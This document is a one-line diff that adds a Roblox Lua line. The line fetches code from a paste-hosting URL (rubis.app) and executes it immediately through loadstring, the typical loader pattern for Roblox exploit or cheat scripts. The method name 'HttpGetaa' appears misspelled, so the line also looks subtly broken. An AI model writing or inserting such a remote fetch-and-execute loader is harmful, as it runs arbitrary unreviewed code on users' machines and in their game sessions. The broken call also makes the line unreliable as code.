@@ -1,0 +1,1 @@
+loadstring(game:HttpGetaa("https://api.rubis.app/v2/scrap/fCPz17MXRUu0YyvD/raw", true))()
